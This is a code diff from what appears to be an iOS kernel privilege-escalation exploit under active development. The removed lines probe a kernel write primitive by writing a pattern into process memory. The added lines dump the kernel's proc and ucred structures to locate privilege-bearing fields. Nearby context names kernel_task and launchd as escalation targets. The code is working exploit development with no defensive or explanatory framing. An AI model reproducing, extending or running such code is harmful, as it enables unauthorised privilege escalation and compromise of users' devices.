@@ -1646,51 +1646,58 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v95: B1b — granularity test. Write a known non-zero value to
-    // proc+0x550 (16-aligned, cold), then read back BOTH +0x550 and +0x558.
-    // If +0x558 changed from baseline, the F2-B write is 16 bytes wide
-    // and 8-mod-16 fields become reachable via their aligned neighbor.
-    BOOL heapWriteOK = NO;
-    BOOL granularity16 = NO;
-    uint64_t baseline550 = 0xDEAD;
-    uint64_t baseline558 = 0xDEAD;
-    if (p && krw_is_f2b_available()) {
-        // Read baselines BEFORE the write
-        krw_kreadbuf(p + 0x550, &baseline550, sizeof(baseline550));
-        krw_kreadbuf(p + 0x558, &baseline558, sizeof(baseline558));
+    // v96: B1b — systematic dump of proc and ucred at 16-aligned offsets.
+    // Goal: find a 16-aligned cold field that affects privileges.
+    BOOL heapWriteOK = YES; // proven in v78/v88/v94/v95
+    if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
+        // --- UCRED DUMP: first 0x80 bytes (16 qwords) ---
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC BASELINE550 addr=%#llx val=%#llx", p + 0x550, baseline550]];
-        [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC BASELINE558 addr=%#llx val=%#llx", p + 0x558, baseline558]];
+            @"DUMP_SYNC UCRED_START addr=%#llx", myUcred]];
+        uint8_t ucredBuf[0x80];
+        memset(ucredBuf, 0xCC, sizeof(ucredBuf));
+        krw_kreadbuf(myUcred, ucredBuf, sizeof(ucredBuf));
+        for (int off = 0; off < 0x80; off += 8) {
+            uint64_t val;
+            memcpy(&val, ucredBuf + off, 8);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"DUMP_SYNC ucred+%#x = %#llx%@",
+                off, val, (off % 16 == 0) ? @" [16-ALIGNED]" : @""]];
+        }
 
-        // Write a distinctive non-zero pattern to proc+0x550 (16-aligned)
-        uint64_t pattern = 0x4141414141414141ULL;
+        // --- PROC DUMP: first 0xA0 bytes (20 qwords) ---
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC FIRE550 addr=%#llx val=%#llx (16-aligned, cold)", p + 0x550, pattern]];
-        int ws = krw_kwrite64_f2b(p + 0x550, pattern);
-        [self writeRunLog:[NSString stringWithFormat:@"B1b_SYNC W550 status=%d", ws]];
+            @"DUMP_SYNC PROC_START addr=%#llx", p]];
+        uint8_t procBuf[0xA0];
+        memset(procBuf, 0xCC, sizeof(procBuf));
+        krw_kreadbuf(p, procBuf, sizeof(procBuf));
+        for (int off = 0; off < 0xA0; off += 8) {
+            uint64_t val;
+            memcpy(&val, procBuf + off, 8);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"DUMP_SYNC proc+%#x = %#llx%@",
+                off, val, (off % 16 == 0) ? @" [16-ALIGNED]" : @""]];
+        }
 
-        // Read back both qwords
-        uint64_t after550 = 0xDEAD;
-        uint64_t after558 = 0xDEAD;
-        krw_kreadbuf(p + 0x550, &after550, sizeof(after550));
-        krw_kreadbuf(p + 0x558, &after558, sizeof(after558));
-        [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC AFTER550 val=%#llx (expect %#llx)", after550, pattern]];
-        [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC AFTER558 val=%#llx (baseline was %#llx)", after558, baseline558]];
+        // --- PROC TASK AREA: 0x760-0x790 (6 qwords) ---
+        [self writeRunLog:@"DUMP_SYNC PROC_TASK_AREA"];
+        uint8_t taskBuf[0x30];
+        memset(taskBuf, 0xCC, sizeof(taskBuf));
+        krw_kreadbuf(p + 0x760, taskBuf, sizeof(taskBuf));
+        for (int off = 0; off < 0x30; off += 8) {
+            uint64_t val;
+            memcpy(&val, taskBuf + off, 8);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"DUMP_SYNC proc+%#x = %#llx%@",
+                0x760 + off, val, ((0x760 + off) % 16 == 0) ? @" [16-ALIGNED]" : @""]];
+        }
 
-        heapWriteOK = (after550 == pattern);
-        granularity16 = (after558 != baseline558);
-        [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC DONE write550=%d granularity16=%d",
-            heapWriteOK ? 1 : 0, granularity16 ? 1 : 0]];
+        [self writeRunLog:@"DUMP_SYNC COMPLETE"];
     } else {
-        [self writeRunLog:@"B1b_SYNC SKIP no proc or no f2b"];
+        [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b write550=%d gran16=%d proc=%#llx (v95: granularity)",
-        heapWriteOK ? 1 : 0, granularity16 ? 1 : 0, p]];
+        @"B1b DUMP proc=%#llx ucred=%#llx (v96: cartography)",
+        p, myUcred]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
     uint64_t targetProcRo = 0;
